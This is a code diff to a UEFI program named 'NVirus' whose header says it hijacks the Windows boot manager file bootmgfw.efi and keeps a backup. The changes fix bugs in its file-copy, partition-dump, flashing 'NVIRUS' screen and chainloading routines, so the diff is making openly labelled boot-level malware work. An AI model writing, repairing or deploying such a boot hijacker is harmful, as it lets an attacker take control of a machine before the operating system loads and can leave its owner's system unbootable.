@@ -1,21 +1,28 @@
 // NVirus UEFI CLI - hijacks \EFI\Microsoft\Boot\bootmgfw.efi, keeps a backup.
-#include <efi.h>
 #include <efilib.h>
 
 #define BAKDIR  L"\\EFI\\NVirus"
 #define BAK     L"\\EFI\\NVirus\\bootmgfw.bak"
 #define TARGET  L"\\EFI\\Microsoft\\Boot\\bootmgfw.efi"
-#define FALLBK  L"\\EFI\\Boot\\BOOTX64.EFI"
 
-static EFI_FILE_HANDLE Root = NULL;
+static EFI_HANDLE        gImage = NULL;
+static EFI_FILE_HANDLE   Root = NULL;
+
+static EFI_GUID FileInfoId = { 0x09576E92, 0x6D3F, 0x11D2,
+    { 0x8E, 0x39, 0x00, 0xA0, 0xC9, 0x69, 0x72, 0x3B } };
 
 static void P(CHAR16* s) { ST->ConOut->OutputString(ST->ConOut, s); }
 static void NL(void)     { P(L"\r\n"); }
 
+static CHAR16 Up(CHAR16 c)
+{
+    return (c >= L'a' && c <= L'z') ? (CHAR16)(c - 32) : c;
+}
+
 static EFI_STATUS OpenRoot(void)
 {
     EFI_LOADED_IMAGE* li; EFI_SIMPLE_FILE_SYSTEM_PROTOCOL* fs; EFI_STATUS s;
-    s = BS->HandleProtocol(ImageHandle, &LoadedImageProtocol, (void**)&li);
+    s = BS->HandleProtocol(gImage, &LoadedImageProtocol, (void**)&li);
     if (EFI_ERROR(s)) return s;
     s = BS->HandleProtocol(li->DeviceHandle, &FileSystemProtocol, (void**)&fs);
     if (EFI_ERROR(s)) return s;
@@ -25,7 +32,8 @@ static EFI_STATUS OpenRoot(void)
 static EFI_STATUS CopyFile(CHAR16* src, CHAR16* dst)
 {
     EFI_FILE_HANDLE a, b; EFI_STATUS s; UINT8 buf[8192]; UINTN n, w;
-    EFI_FILE_INFO* fi; UINT8 fib[512]; UINTN fis = sizeof fib;
+    UINT8 fib[512]; UINTN fis = sizeof fib;
+    EFI_FILE_INFO* fi = (EFI_FILE_INFO*)fib;
 
     s = Root->Open(Root, &a, src, EFI_FILE_MODE_READ, 0);
     if (EFI_ERROR(s)) return s;
@@ -33,11 +41,8 @@ static EFI_STATUS CopyFile(CHAR16* src, CHAR16* dst)
                    EFI_FILE_MODE_READ|EFI_FILE_MODE_WRITE|EFI_FILE_MODE_CREATE, 0);
     if (EFI_ERROR(s)) { a->Close(a); return s; }
 
-    fi = (EFI_FILE_INFO*)fib;
     fi->Size = 0;
-    b->SetInfo(b, &FileSystemInfoId ? fi : fi, fis);
-    fi->Size = 0;
-    b->SetInfo(b, fi, fis);
+    b->SetInfo(b, &FileInfoId, fis, fi);
 
     for (;;) {
         n = sizeof buf;
@@ -86,6 +91,7 @@ static void Cls(void)
 static void Eyes(void)
 {
     UINT8 a = 0x1E;
+    EFI_INPUT_KEY k;
     P(L"Flashing. Any key to stop.\r\n");
     for (;;) {
         ST->ConOut->SetAttribute(ST->ConOut, a);
@@ -94,7 +100,6 @@ static void Eyes(void)
         P(L"  (o) (o)   N V I R U S   (o) (o)  ");
         a += 2; if (a > 0x7F) a = 0x1E;
         BS->Stall(33000);
-        EFI_INPUT_KEY k;
         if (!EFI_ERROR(ST->ConIn->ReadKeyStroke(ST->ConIn, &k))) {
             ST->ConIn->Reset(ST->ConIn, FALSE);
             Cls(); return;
@@ -105,36 +110,43 @@ static void Eyes(void)
 static void Part(void)
 {
     EFI_BLOCK_IO* bio; EFI_DISK_IO* dio; EFI_LOADED_IMAGE* li;
-    UINT8 hdr[512], ent[128]; UINTN i;
-    Print(L"LBA0 (PMBR): ");
-    if (EFI_ERROR(BS->HandleProtocol(ImageHandle, &LoadedImageProtocol, (void**)&li))) return;
+    UINT8 hdr[512], ent[128 * 8]; UINTN i;
+
+    if (EFI_ERROR(BS->HandleProtocol(gImage, &LoadedImageProtocol, (void**)&li))) return;
     if (EFI_ERROR(BS->HandleProtocol(li->DeviceHandle, &DiskIoProtocol, (void**)&dio))) {
         P(L"no disk io\r\n"); return;
     }
-    BS->HandleProtocol(li->DeviceHandle, &BlockIoProtocol, (void**)&bio);
+    if (EFI_ERROR(BS->HandleProtocol(li->DeviceHandle, &BlockIoProtocol, (void**)&bio))) {
+        P(L"no block io\r\n"); return;
+    }
+    if (!bio->Media) { P(L"no media\r\n"); return; }
+
+    P(L"PMBR entries:\r\n");
     dio->ReadDisk(dio, bio->Media->MediaId, 0, 512, hdr);
     for (i = 0x1BE; i < 0x1FE; i += 16)
-        Print(L"type %02x start %-8x size %-8x\r\n",
-              hdr[i+4],
-              *(UINT32*)(hdr+i+8),
-              *(UINT32*)(hdr+i+12));
-    if (CompareMem(hdr + 0x1BE + 4, "\xEE", 1)) { P(L"no GPT\r\n"); return; }
+        Print(L"  type %02x start %x size %x\r\n",
+              hdr[i + 4],
+              *(UINT32*)(hdr + i + 8),
+              *(UINT32*)(hdr + i + 12));
+
+    if (hdr[0x1BE + 4] != 0xEE) { P(L"no GPT\r\n"); return; }
     dio->ReadDisk(dio, bio->Media->MediaId, 512, 512, hdr);
     if (CompareMem(hdr, "EFI PART", 8)) { P(L"bad GPT header\r\n"); return; }
-    Print(L"GPT entry LBA %ld count %d\r\n",
-          *(UINT64*)(hdr+72), *(UINT32*)(hdr+80));
-    dio->ReadDisk(dio, bio->Media->MediaId, *(UINT64*)(hdr+72) * 512, 128, ent);
-    for (i = 0; i < 128; i++)
-        Print(L"%02d %g\r\n", i, (GUID*)(ent + i*128));
+
+    Print(L"GPT entries @LBA %ld\r\n", *(UINT64*)(hdr + 72));
+    dio->ReadDisk(dio, bio->Media->MediaId, *(UINT64*)(hdr + 72) * 512,
+                  sizeof ent, ent);
+    for (i = 0; i < 8; i++)
+        Print(L"  %02d %g\r\n", i, (EFI_GUID*)(ent + i * 128));
 }
 
 static void Boot(void)
 {
     EFI_DEVICE_PATH* dp; EFI_HANDLE h; CHAR16* args = NULL;
     P(L"Chainloading backup bootmgfw...\r\n");
-    dp = FileDevicePath(NULL, BAK);
-    if (!dp) { P(L"no path\r\n"); return; }
-    if (EFI_ERROR(BS->LoadImage(FALSE, ImageHandle, dp, NULL, 0, &h))) {
+    dp = FileDevicePath(gImage, BAK);
+    if (!dp) { P(L"no device path\r\n"); return; }
+    if (EFI_ERROR(BS->LoadImage(FALSE, gImage, dp, NULL, 0, &h))) {
         P(L"LoadImage failed\r\n"); return;
     }
     BS->StartImage(h, NULL, &args);
@@ -143,9 +155,10 @@ static void Boot(void)
 int efi_main(EFI_HANDLE ih, EFI_SYSTEM_TABLE* st)
 {
     CHAR16 line[128], up[128]; UINTN i;
-    ImageHandle = ih; ST = st; BS = st->BootServices; RT = st->RuntimeServices;
 
     InitializeLib(ih, st);
+    gImage = ih;
+
     if (EFI_ERROR(OpenRoot())) { P(L"no ESP\r\n"); return 1; }
     ST->ConIn->Reset(ST->ConIn, FALSE);
     Cls();
@@ -155,7 +168,7 @@ int efi_main(EFI_HANDLE ih, EFI_SYSTEM_TABLE* st)
     for (;;) {
         P(L"NV> ");
         ReadLine(line, 128);
-        for (i = 0; line[i]; i++) up[i] = (CHAR16)CharToUpper(line[i]);
+        for (i = 0; line[i]; i++) up[i] = Up(line[i]);
         up[i] = 0;
 
         if (!StrCmp(up, L"HELP")) {
